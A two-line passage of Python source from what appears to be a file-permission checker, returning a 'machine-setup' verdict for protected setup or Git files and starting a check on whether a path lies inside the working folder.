         return Verdict("user", ["machine-setup"], "the file is protected board rights or Git setup")
     if not inside_folder(path, cwd) or not forms:
